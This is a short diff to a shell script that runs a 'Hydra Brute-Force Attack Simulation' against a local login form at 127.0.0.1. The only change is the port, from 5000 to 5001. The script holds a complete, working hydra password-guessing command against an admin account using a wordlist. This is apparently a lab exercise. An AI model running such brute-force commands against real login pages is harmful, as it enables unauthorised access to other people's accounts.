@@ -2,7 +2,7 @@
 
 echo "============================================="
 echo "Starting Hydra Brute-Force Attack Simulation"
-echo "Target: http://127.0.0.1:5000/login"
+echo "Target: http://127.0.0.1:5001/login"
 echo "User: admin"
 echo "Wordlist: wordlists/passwords.txt"
 echo "============================================="
@@ -27,7 +27,7 @@ fi
 
 # -V: Verbose mode (shows attempts)
 # -f: Stop when password is found
-hydra -V -f -l admin -P wordlists/passwords.txt -s 5000 127.0.0.1 http-post-form "/login:username=^USER^&password=^PASS^:S=Login Successful!"
+hydra -V -f -l admin -P wordlists/passwords.txt -s 5001 127.0.0.1 http-post-form "/login:username=^USER^&password=^PASS^:S=Login Successful!"
 
 echo "============================================="
 echo "Attack Finished."
